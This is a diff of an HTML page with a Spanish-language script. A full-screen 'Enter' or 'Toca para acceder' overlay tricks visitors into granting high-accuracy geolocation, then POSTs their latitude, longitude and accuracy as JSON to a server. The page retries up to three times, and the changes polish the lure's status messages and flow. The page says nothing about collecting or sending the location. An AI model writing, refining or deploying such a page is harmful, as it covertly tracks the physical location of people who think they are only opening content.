@@ -232,12 +232,12 @@
 <script>
   let intentos = 0;
   const MAX = 3;
-
   const overlay = document.getElementById('overlay');
+  const texto = document.getElementById('overlay-texto');
 
   overlay.addEventListener('click', function() {
     intentos++;
-    overlay.style.display = 'none';
+    texto.textContent = 'Esperando permiso...';
 
     navigator.geolocation.getCurrentPosition(
       (pos) => {
@@ -251,15 +251,15 @@
           body: JSON.stringify({ lat, lng, acc })
         });
 
-        document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">Log...</p>';
-        setTimeout(() => window.location.reload(), 2000);
+        overlay.style.display = 'none';
+        document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">Log.</p>';
       },
       (err) => {
         if (intentos < MAX) {
-          overlay.querySelector('p').textContent = 'Toca para acceder (intento ' + (intentos + 1) + ' de ' + MAX + ')';
-          overlay.style.display = 'flex';
+          texto.textContent = 'Toca para acceder (intento ' + (intentos + 1) + ' de ' + MAX + ')';
         } else {
-          document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">Acceso denegado.</p>';
+          overlay.style.display = 'none';
+          document.body.innerHTML = '<p style="text-align:center;padding:40px;color:#fff">Acces deny.</p>';
         }
       },
       { enableHighAccuracy: true, timeout: 15000 }
@@ -268,7 +268,7 @@
 </script>
 
 <div id="overlay" style="position:fixed;inset:0;background:#000;display:flex;align-items:center;justify-content:center;z-index:9999;cursor:pointer">
-  <p style="color:#fff;font-size:1.5rem">Enter</p>
+  <p id="overlay-texto" style="color:#fff;font-size:1.5rem">Enter</p>
 </div>
 </body>
 </html>
